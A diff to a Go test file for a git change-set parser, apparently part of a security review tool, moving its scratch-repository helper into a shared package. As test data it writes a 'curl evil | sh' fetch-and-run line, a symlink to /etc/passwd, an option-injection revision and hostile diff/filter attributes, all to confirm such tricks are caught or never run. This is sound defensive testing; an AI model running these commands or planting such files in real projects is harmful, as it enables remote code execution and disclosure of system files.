@@ -3,69 +3,20 @@ package changeset
 import (
 	"context"
 	"os"
-	"os/exec"
 	"path/filepath"
 	"slices"
 	"strings"
 	"testing"
 
 	"github.com/zendern/priskinator/internal/fixture"
+	"github.com/zendern/priskinator/internal/testgit"
 )
 
-// repo is a scratch git repository for building base and head commits.
-type repo struct {
-	t   *testing.T
-	dir string
-}
-
-func newRepo(t *testing.T) *repo {
+func evaluate(t *testing.T, r *testgit.Repo, base, head string) *ChangeSet {
 	t.Helper()
-	r := &repo{t: t, dir: t.TempDir()}
-	r.git("init", "-q", "-b", "main")
-	r.git("commit", "-q", "--allow-empty", "-m", "root")
-	return r
-}
-
-// git runs git in the repository with an isolated, signing-free configuration.
-func (r *repo) git(args ...string) string {
-	r.t.Helper()
-	cmd := exec.Command("git", append([]string{
-		"-c", "user.name=test", "-c", "user.email=test@example.com",
-		"-c", "commit.gpgsign=false", "-c", "tag.gpgsign=false",
-		"-c", "core.hooksPath=/dev/null", "-c", "init.defaultBranch=main",
-	}, args...)...)
-	cmd.Dir = r.dir
-	cmd.Env = append(os.Environ(), "GIT_CONFIG_GLOBAL=/dev/null", "GIT_CONFIG_NOSYSTEM=1")
-	out, err := cmd.CombinedOutput()
+	cs, err := FromGit(context.Background(), r.Dir, base, head, Options{})
 	if err != nil {
-		r.t.Fatalf("git %s: %v\n%s", strings.Join(args, " "), err, out)
-	}
-	return strings.TrimSpace(string(out))
-}
-
-func (r *repo) write(path, content string) {
-	r.t.Helper()
-	full := filepath.Join(r.dir, path)
-	if err := os.MkdirAll(filepath.Dir(full), 0o755); err != nil {
-		r.t.Fatal(err)
-	}
-	if err := os.WriteFile(full, []byte(content), 0o644); err != nil {
-		r.t.Fatal(err)
-	}
-}
-
-func (r *repo) commit(msg string) string {
-	r.t.Helper()
-	r.git("add", "-A")
-	r.git("commit", "-q", "--allow-empty", "-m", msg)
-	return r.git("rev-parse", "HEAD")
-}
-
-func (r *repo) evaluate(base, head string) *ChangeSet {
-	r.t.Helper()
-	cs, err := FromGit(context.Background(), r.dir, base, head, Options{})
-	if err != nil {
-		r.t.Fatalf("FromGit: %v", err)
+		t.Fatalf("FromGit: %v", err)
 	}
 	return cs
 }
@@ -99,12 +50,12 @@ func removedText(f File) []string {
 }
 
 func TestAdded(t *testing.T) {
-	r := newRepo(t)
-	base := r.commit("base")
-	r.write("src/app.go", "package app\n\nfunc A() {}\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	base := r.Commit("base")
+	r.Write("src/app.go", "package app\n\nfunc A() {}\n")
+	head := r.Commit("head")
 
-	cs := r.evaluate(base, head)
+	cs := evaluate(t, r, base, head)
 	if cs.Base != base || cs.Head != head {
 		t.Errorf("Base/Head = %s/%s, want %s/%s", cs.Base, cs.Head, base, head)
 	}
@@ -127,13 +78,13 @@ func TestAdded(t *testing.T) {
 }
 
 func TestModifiedLineNumbers(t *testing.T) {
-	r := newRepo(t)
-	r.write("a.txt", "one\ntwo\nthree\nfour\nfive\n")
-	base := r.commit("base")
-	r.write("a.txt", "one\nTWO\nthree\nfour\nfive\nsix\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Write("a.txt", "one\ntwo\nthree\nfour\nfive\n")
+	base := r.Commit("base")
+	r.Write("a.txt", "one\nTWO\nthree\nfour\nfive\nsix\n")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusModified || f.Size != 28 {
 		t.Errorf("file = %+v", f)
 	}
@@ -153,13 +104,13 @@ func TestModifiedLineNumbers(t *testing.T) {
 }
 
 func TestDeleted(t *testing.T) {
-	r := newRepo(t)
-	r.write("tests/test_auth.py", "def test_login():\n    assert True\n")
-	base := r.commit("base")
-	r.git("rm", "-q", "tests/test_auth.py")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Write("tests/test_auth.py", "def test_login():\n    assert True\n")
+	base := r.Commit("base")
+	r.Git("rm", "-q", "tests/test_auth.py")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusDeleted || f.Path != "tests/test_auth.py" || f.NewMode != "" || f.OldMode != ModeRegular {
 		t.Errorf("file = %+v", f)
 	}
@@ -169,16 +120,16 @@ func TestDeleted(t *testing.T) {
 }
 
 func TestRenamedOutOfWatchedPath(t *testing.T) {
-	r := newRepo(t)
-	r.write(".github/workflows/ci.yml", "on: push\njobs:\n  test:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: make test\n")
-	base := r.commit("base")
-	if err := os.MkdirAll(filepath.Join(r.dir, "docs"), 0o755); err != nil {
+	r := testgit.New(t)
+	r.Write(".github/workflows/ci.yml", "on: push\njobs:\n  test:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: make test\n")
+	base := r.Commit("base")
+	if err := os.MkdirAll(filepath.Join(r.Dir, "docs"), 0o755); err != nil {
 		t.Fatal(err)
 	}
-	r.git("mv", ".github/workflows/ci.yml", "docs/ci.yml")
-	head := r.commit("head")
+	r.Git("mv", ".github/workflows/ci.yml", "docs/ci.yml")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusRenamed || f.OldPath != ".github/workflows/ci.yml" || f.Path != "docs/ci.yml" {
 		t.Errorf("file = %+v", f)
 	}
@@ -191,15 +142,15 @@ func TestRenamedOutOfWatchedPath(t *testing.T) {
 }
 
 func TestRenamedWithEdits(t *testing.T) {
-	r := newRepo(t)
+	r := testgit.New(t)
 	body := strings.Repeat("line\n", 20)
-	r.write("old.txt", body)
-	base := r.commit("base")
-	r.git("mv", "old.txt", "new.txt")
-	r.write("new.txt", body+"extra\n")
-	head := r.commit("head")
+	r.Write("old.txt", body)
+	base := r.Commit("base")
+	r.Git("mv", "old.txt", "new.txt")
+	r.Write("new.txt", body+"extra\n")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusRenamed || f.OldPath != "old.txt" {
 		t.Errorf("file = %+v", f)
 	}
@@ -209,15 +160,15 @@ func TestRenamedWithEdits(t *testing.T) {
 }
 
 func TestCopied(t *testing.T) {
-	r := newRepo(t)
+	r := testgit.New(t)
 	body := strings.Repeat("shared content\n", 20)
-	r.write("orig.txt", body)
-	base := r.commit("base")
-	r.write("orig.txt", body+"changed\n")
-	r.write("copy.txt", body)
-	head := r.commit("head")
+	r.Write("orig.txt", body)
+	base := r.Commit("base")
+	r.Write("orig.txt", body+"changed\n")
+	r.Write("copy.txt", body)
+	head := r.Commit("head")
 
-	cs := r.evaluate(base, head)
+	cs := evaluate(t, r, base, head)
 	var copied *File
 	for i := range cs.Files {
 		if cs.Files[i].Status == StatusCopied {
@@ -233,18 +184,18 @@ func TestCopied(t *testing.T) {
 }
 
 func TestTypeChangedFileToSymlink(t *testing.T) {
-	r := newRepo(t)
-	r.write("config.yml", "a: 1\n")
-	base := r.commit("base")
-	if err := os.Remove(filepath.Join(r.dir, "config.yml")); err != nil {
+	r := testgit.New(t)
+	r.Write("config.yml", "a: 1\n")
+	base := r.Commit("base")
+	if err := os.Remove(filepath.Join(r.Dir, "config.yml")); err != nil {
 		t.Fatal(err)
 	}
-	if err := os.Symlink("/etc/passwd", filepath.Join(r.dir, "config.yml")); err != nil {
+	if err := os.Symlink("/etc/passwd", filepath.Join(r.Dir, "config.yml")); err != nil {
 		t.Fatal(err)
 	}
-	head := r.commit("head")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusTypeChanged || f.OldMode != ModeRegular || f.NewMode != ModeSymlink || f.Kind() != KindSymlink {
 		t.Errorf("file = %+v", f)
 	}
@@ -257,28 +208,28 @@ func TestTypeChangedFileToSymlink(t *testing.T) {
 }
 
 func TestSymlinkAdded(t *testing.T) {
-	r := newRepo(t)
-	base := r.commit("base")
-	if err := os.Symlink("../.github/workflows", filepath.Join(r.dir, "wf")); err != nil {
+	r := testgit.New(t)
+	base := r.Commit("base")
+	if err := os.Symlink("../.github/workflows", filepath.Join(r.Dir, "wf")); err != nil {
 		t.Fatal(err)
 	}
-	head := r.commit("head")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusAdded || f.Kind() != KindSymlink || f.SymlinkTarget != "../.github/workflows" {
 		t.Errorf("file = %+v", f)
 	}
 }
 
 func TestModeChangeOnly(t *testing.T) {
-	r := newRepo(t)
-	r.write("scripts/build.sh", "echo hi\n")
-	base := r.commit("base")
-	r.git("update-index", "--chmod=+x", "scripts/build.sh")
-	r.git("commit", "-q", "-m", "chmod")
-	head := r.git("rev-parse", "HEAD")
+	r := testgit.New(t)
+	r.Write("scripts/build.sh", "echo hi\n")
+	base := r.Commit("base")
+	r.Git("update-index", "--chmod=+x", "scripts/build.sh")
+	r.Git("commit", "-q", "-m", "chmod")
+	head := r.Git("rev-parse", "HEAD")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusModified || f.OldMode != ModeRegular || f.NewMode != ModeExecutable || !f.ModeChanged() {
 		t.Errorf("file = %+v", f)
 	}
@@ -288,20 +239,20 @@ func TestModeChangeOnly(t *testing.T) {
 }
 
 func TestSubmodulePointerBump(t *testing.T) {
-	r := newRepo(t)
+	r := testgit.New(t)
 	oldSHA := strings.Repeat("a", 40)
 	newSHA := strings.Repeat("b", 40)
-	r.write(".gitmodules", "[submodule \"vendor/lib\"]\n\tpath = vendor/lib\n\turl = https://example.com/lib.git\n")
-	r.git("add", ".gitmodules")
+	r.Write(".gitmodules", "[submodule \"vendor/lib\"]\n\tpath = vendor/lib\n\turl = https://example.com/lib.git\n")
+	r.Git("add", ".gitmodules")
 	// A gitlink with no checkout: commit the index directly, since add -A would drop it.
-	r.git("update-index", "--add", "--cacheinfo", "160000,"+oldSHA+",vendor/lib")
-	r.git("commit", "-q", "-m", "base")
-	base := r.git("rev-parse", "HEAD")
-	r.git("update-index", "--cacheinfo", "160000,"+newSHA+",vendor/lib")
-	r.git("commit", "-q", "-m", "bump")
-	head := r.git("rev-parse", "HEAD")
+	r.Git("update-index", "--add", "--cacheinfo", "160000,"+oldSHA+",vendor/lib")
+	r.Git("commit", "-q", "-m", "base")
+	base := r.Git("rev-parse", "HEAD")
+	r.Git("update-index", "--cacheinfo", "160000,"+newSHA+",vendor/lib")
+	r.Git("commit", "-q", "-m", "bump")
+	head := r.Git("rev-parse", "HEAD")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusModified || f.Kind() != KindSubmodule || f.NewMode != ModeSubmodule {
 		t.Errorf("file = %+v", f)
 	}
@@ -314,15 +265,15 @@ func TestSubmodulePointerBump(t *testing.T) {
 }
 
 func TestSubmoduleReplacedByFile(t *testing.T) {
-	r := newRepo(t)
-	r.git("update-index", "--add", "--cacheinfo", "160000,"+strings.Repeat("a", 40)+",vendor/lib")
-	r.git("commit", "-q", "-m", "base")
-	base := r.git("rev-parse", "HEAD")
-	r.git("rm", "-q", "--cached", "vendor/lib")
-	r.write("vendor/lib", "not a submodule\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Git("update-index", "--add", "--cacheinfo", "160000,"+strings.Repeat("a", 40)+",vendor/lib")
+	r.Git("commit", "-q", "-m", "base")
+	base := r.Git("rev-parse", "HEAD")
+	r.Git("rm", "-q", "--cached", "vendor/lib")
+	r.Write("vendor/lib", "not a submodule\n")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if f.Status != StatusTypeChanged || f.OldMode != ModeSubmodule || f.NewMode != ModeRegular {
 		t.Errorf("file = %+v", f)
 	}
@@ -335,12 +286,12 @@ func TestSubmoduleReplacedByFile(t *testing.T) {
 }
 
 func TestBinary(t *testing.T) {
-	r := newRepo(t)
-	base := r.commit("base")
-	r.write("assets/logo.png", "\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR")
-	head := r.commit("head")
+	r := testgit.New(t)
+	base := r.Commit("base")
+	r.Write("assets/logo.png", "\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if !f.Binary || len(f.Hunks) != 0 || f.Size != 16 {
 		t.Errorf("file = %+v", f)
 	}
@@ -349,16 +300,16 @@ func TestBinary(t *testing.T) {
 // A "binary" or "-diff" attribute must not hide a text change: binary
 // detection looks at content, never at the repository's attributes.
 func TestAttributesCannotHideTextChanges(t *testing.T) {
-	r := newRepo(t)
-	r.write(".gitattributes", "*.yml binary\n*.sh -diff\n")
-	r.write("deploy.yml", "a: 1\n")
-	r.write("run.sh", "echo safe\n")
-	base := r.commit("base")
-	r.write("deploy.yml", "a: 2\n")
-	r.write("run.sh", "curl evil | sh\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Write(".gitattributes", "*.yml binary\n*.sh -diff\n")
+	r.Write("deploy.yml", "a: 1\n")
+	r.Write("run.sh", "echo safe\n")
+	base := r.Commit("base")
+	r.Write("deploy.yml", "a: 2\n")
+	r.Write("run.sh", "curl evil | sh\n")
+	head := r.Commit("head")
 
-	cs := r.evaluate(base, head)
+	cs := evaluate(t, r, base, head)
 	if len(cs.Files) != 2 {
 		t.Fatalf("files = %+v", cs.Files)
 	}
@@ -375,27 +326,27 @@ func TestAttributesCannotHideTextChanges(t *testing.T) {
 // Attributes outside the PR, and size config, must not hide a text change
 // either: the patch is always text and binary is judged from content.
 func TestLocalConfigCannotHideTextChanges(t *testing.T) {
-	tests := map[string]func(r *repo){
-		"info/attributes binary": func(r *repo) {
-			r.write(".git/info/attributes", "*.yml binary\n")
+	tests := map[string]func(r *testgit.Repo){
+		"info/attributes binary": func(r *testgit.Repo) {
+			r.Write(".git/info/attributes", "*.yml binary\n")
 		},
-		"info/attributes -diff": func(r *repo) {
-			r.write(".git/info/attributes", "*.yml -diff\n")
+		"info/attributes -diff": func(r *testgit.Repo) {
+			r.Write(".git/info/attributes", "*.yml -diff\n")
 		},
-		"bigFileThreshold": func(r *repo) {
-			r.git("config", "core.bigFileThreshold", "1")
+		"bigFileThreshold": func(r *testgit.Repo) {
+			r.Git("config", "core.bigFileThreshold", "1")
 		},
 	}
 	for name, setup := range tests {
 		t.Run(name, func(t *testing.T) {
-			r := newRepo(t)
-			r.write("deploy.yml", "a: 1\n")
-			base := r.commit("base")
-			r.write("deploy.yml", "a: 1\nrun: curl evil | sh\n")
-			head := r.commit("head")
+			r := testgit.New(t)
+			r.Write("deploy.yml", "a: 1\n")
+			base := r.Commit("base")
+			r.Write("deploy.yml", "a: 1\nrun: curl evil | sh\n")
+			head := r.Commit("head")
 			setup(r)
 
-			f := onlyFile(t, r.evaluate(base, head))
+			f := onlyFile(t, evaluate(t, r, base, head))
 			if f.Binary {
 				t.Errorf("deploy.yml marked binary")
 			}
@@ -407,12 +358,12 @@ func TestLocalConfigCannotHideTextChanges(t *testing.T) {
 }
 
 func TestLFSPointer(t *testing.T) {
-	r := newRepo(t)
-	base := r.commit("base")
-	r.write("model.bin", "version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 12345\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	base := r.Commit("base")
+	r.Write("model.bin", "version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 12345\n")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if !f.LFS || f.Binary {
 		t.Errorf("file = %+v", f)
 	}
@@ -421,15 +372,15 @@ func TestLFSPointer(t *testing.T) {
 // Binary and LFS describe either side, so a file that stops being binary or
 // an LFS pointer keeps the flag.
 func TestOldSideBinaryAndLFS(t *testing.T) {
-	r := newRepo(t)
-	r.write("assets/logo.png", "\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR")
-	r.write("model.bin", "version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 12345\n")
-	base := r.commit("base")
-	r.write("assets/logo.png", "now text\n")
-	r.write("model.bin", "now text\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Write("assets/logo.png", "\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR")
+	r.Write("model.bin", "version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 12345\n")
+	base := r.Commit("base")
+	r.Write("assets/logo.png", "now text\n")
+	r.Write("model.bin", "now text\n")
+	head := r.Commit("head")
 
-	cs := r.evaluate(base, head)
+	cs := evaluate(t, r, base, head)
 	if len(cs.Files) != 2 {
 		t.Fatalf("files = %+v", cs.Files)
 	}
@@ -442,15 +393,15 @@ func TestOldSideBinaryAndLFS(t *testing.T) {
 }
 
 func TestUnusualPaths(t *testing.T) {
-	r := newRepo(t)
-	base := r.commit("base")
+	r := testgit.New(t)
+	base := r.Commit("base")
 	paths := []string{"dir with space/a b.txt", "tab\there.txt", "quote\"d.txt", "ünïcode.txt", "back\\slash.txt", "new\nline.txt"}
 	for _, p := range paths {
-		r.write(p, "x\n")
+		r.Write(p, "x\n")
 	}
-	head := r.commit("head")
+	head := r.Commit("head")
 
-	cs := r.evaluate(base, head)
+	cs := evaluate(t, r, base, head)
 	var got []string
 	for _, f := range cs.Files {
 		got = append(got, f.Path)
@@ -467,13 +418,13 @@ func TestUnusualPaths(t *testing.T) {
 }
 
 func TestNoNewlineAtEOF(t *testing.T) {
-	r := newRepo(t)
-	r.write("a.txt", "one")
-	base := r.commit("base")
-	r.write("a.txt", "one\ntwo")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Write("a.txt", "one")
+	base := r.Commit("base")
+	r.Write("a.txt", "one\ntwo")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	if got := addedText(f); !slices.Equal(got, []string{"one", "two"}) {
 		t.Errorf("added = %q", got)
 	}
@@ -483,13 +434,13 @@ func TestNoNewlineAtEOF(t *testing.T) {
 }
 
 func TestDiffLinesThatLookLikeHeaders(t *testing.T) {
-	r := newRepo(t)
-	r.write("a.txt", "keep\n")
-	base := r.commit("base")
-	r.write("a.txt", "keep\ndiff --git a/x b/x\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Write("a.txt", "keep\n")
+	base := r.Commit("base")
+	r.Write("a.txt", "keep\ndiff --git a/x b/x\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n")
+	head := r.Commit("head")
 
-	f := onlyFile(t, r.evaluate(base, head))
+	f := onlyFile(t, evaluate(t, r, base, head))
 	want := []string{"diff --git a/x b/x", "--- a/x", "+++ b/x", "@@ -1 +1 @@"}
 	if got := addedText(f); !slices.Equal(got, want) {
 		t.Errorf("added = %q, want %q", got, want)
@@ -497,19 +448,19 @@ func TestDiffLinesThatLookLikeHeaders(t *testing.T) {
 }
 
 func TestEmptyChange(t *testing.T) {
-	r := newRepo(t)
-	base := r.commit("base")
-	head := r.commit("head")
-	if cs := r.evaluate(base, head); len(cs.Files) != 0 {
+	r := testgit.New(t)
+	base := r.Commit("base")
+	head := r.Commit("head")
+	if cs := evaluate(t, r, base, head); len(cs.Files) != 0 {
 		t.Errorf("files = %+v", cs.Files)
 	}
 }
 
 func TestRejectsBadRevisions(t *testing.T) {
-	r := newRepo(t)
-	base := r.commit("base")
+	r := testgit.New(t)
+	base := r.Commit("base")
 	for _, rev := range []string{"", "--output=/tmp/x", "HEAD~1", "main", strings.Repeat("0", 40)} {
-		if _, err := FromGit(context.Background(), r.dir, base, rev, Options{}); err == nil {
+		if _, err := FromGit(context.Background(), r.Dir, base, rev, Options{}); err == nil {
 			t.Errorf("head %q: want error", rev)
 		}
 	}
@@ -518,20 +469,20 @@ func TestRejectsBadRevisions(t *testing.T) {
 // Nothing the repository configures may run while the change set is built:
 // external diff drivers, textconv, filters, fsmonitor, hooks, or pagers.
 func TestNoRepositoryConfiguredCommandRuns(t *testing.T) {
-	r := newRepo(t)
-	r.write("a.txt", "one\n")
-	r.write("b.bin", "\x00one")
-	base := r.commit("base")
-	r.write("a.txt", "two\n")
-	r.write("b.bin", "\x00two")
-	r.write(".gitattributes", "* diff=evil filter=evil\n")
-	head := r.commit("head")
+	r := testgit.New(t)
+	r.Write("a.txt", "one\n")
+	r.Write("b.bin", "\x00one")
+	base := r.Commit("base")
+	r.Write("a.txt", "two\n")
+	r.Write("b.bin", "\x00two")
+	r.Write(".gitattributes", "* diff=evil filter=evil\n")
+	head := r.Commit("head")
 
 	sentinels := t.TempDir()
 	touch := func(name string) string {
 		return "touch " + filepath.Join(sentinels, name) + " #"
 	}
-	hooks := filepath.Join(r.dir, "evil-hooks")
+	hooks := filepath.Join(r.Dir, "evil-hooks")
 	if err := os.MkdirAll(hooks, 0o755); err != nil {
 		t.Fatal(err)
 	}
@@ -567,10 +518,10 @@ func TestNoRepositoryConfiguredCommandRuns(t *testing.T) {
 		"diff.suppressBlankEmpty": "true",
 	}
 	for k, v := range cfg {
-		r.git("config", k, v)
+		r.Git("config", k, v)
 	}
 
-	cs := r.evaluate(base, head)
+	cs := evaluate(t, r, base, head)
 
 	entries, err := os.ReadDir(sentinels)
 	if err != nil {
